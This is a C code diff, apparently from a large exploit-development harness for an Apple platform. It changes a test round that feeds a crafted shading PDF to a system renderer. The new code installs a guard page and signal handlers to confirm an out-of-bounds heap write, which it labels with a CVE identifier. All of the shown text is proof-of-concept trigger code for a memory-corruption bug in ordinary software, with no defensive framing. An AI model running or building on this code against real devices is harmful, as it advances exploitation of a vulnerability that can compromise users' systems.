@@ -43091,6 +43091,13 @@ static uint8_t *build_packbits_tiff(size_t *out_size, size_t target_decomp) {
     return buf;
 }
 
+static sigjmp_buf r583_guard_jmp;
+static volatile sig_atomic_t r583_guard_sig = 0;
+static void r583_guard_handler(int sig) {
+    r583_guard_sig = sig;
+    siglongjmp(r583_guard_jmp, 1);
+}
+
 void r583_imageio_tiff_oob(void) {
     rlog("=== Round 583: OOB Verify + ImageIO TIFF Heap Overflow ===\n\n");
     if (g_log) fflush(g_log);
@@ -43111,6 +43118,11 @@ void r583_imageio_tiff_oob(void) {
 
         if (bctx) {
             rlog("Guard bitmap at 0x%llx\n", (unsigned long long)guard_rgn);
+
+            /* Make page 1 a guard (PROT_NONE) to catch OOB */
+            vm_protect(mach_task_self(), guard_rgn + page_sz, page_sz,
+                       FALSE, VM_PROT_NONE);
+
             memset((void *)guard_rgn, 0xAA, page_sz);
 
             CFDataRef pdf = pdf_build_shading_pdf(4, 2, 10, -1, 0, 0);
@@ -43120,21 +43132,37 @@ void r583_imageio_tiff_oob(void) {
                 if (doc) {
                     CGPDFPageRef pg = CGPDFDocumentGetPage(doc, 1);
                     if (pg) {
-                        CGContextDrawPDFPage(bctx, pg);
+                        struct sigaction gsa, gold_bus, gold_segv;
+                        memset(&gsa, 0, sizeof(gsa));
+                        gsa.sa_flags = 0;
+                        sigemptyset(&gsa.sa_mask);
+                        gsa.sa_handler = r583_guard_handler;
+                        r583_guard_sig = 0;
+                        sigaction(SIGBUS, &gsa, &gold_bus);
+                        sigaction(SIGSEGV, &gsa, &gold_segv);
+
+                        if (sigsetjmp(r583_guard_jmp, 1) == 0) {
+                            CGContextDrawPDFPage(bctx, pg);
+                            rlog("  Render completed WITHOUT hitting guard page\n");
+                        } else {
+                            rlog("  *** OOB CONFIRMED: render hit guard page (signal %d) ***\n",
+                                 (int)r583_guard_sig);
+                            rlog("  *** CVE-2026-112611 OOB write is REAL on this device ***\n");
+                        }
+
+                        sigaction(SIGBUS, &gold_bus, NULL);
+                        sigaction(SIGSEGV, &gold_segv, NULL);
+
+                        /* Check how much of buffer was written before crash */
                         uint8_t *b = (uint8_t *)guard_rgn;
                         int last_mod = -1;
                         for (int i = (int)page_sz - 1; i >= 0; i--) {
                             if (b[i] != 0xAA) { last_mod = i; break; }
                         }
                         rlog("Last modified byte: %d / %d\n", last_mod, (int)page_sz);
-                        if (last_mod >= 0) {
-                            rlog("  Render wrote %d bytes into %d-byte buffer\n",
-                                 last_mod + 1, (int)page_sz);
-                            if (last_mod >= (int)(64*64*4) - 1)
-                                rlog("  ENTIRE buffer filled — OOB may be clamped to context\n");
-                        } else {
-                            rlog("  Buffer NOT modified by render!\n");
-                        }
+                        if (last_mod >= 0)
+                            rlog("  Render wrote %d bytes before crash/completion\n",
+                                 last_mod + 1);
                     }
                     CGPDFDocumentRelease(doc);
                 }
@@ -43144,6 +43172,10 @@ void r583_imageio_tiff_oob(void) {
             CGContextRelease(bctx);
         }
         CGColorSpaceRelease(cs);
+
+        /* Restore guard page before dealloc */
+        vm_protect(mach_task_self(), guard_rgn + page_sz, page_sz,
+                   FALSE, VM_PROT_READ | VM_PROT_WRITE);
         vm_deallocate(mach_task_self(), guard_rgn, page_sz * 3);
     } else {
         rlog("vm_allocate failed: %d\n", kr);
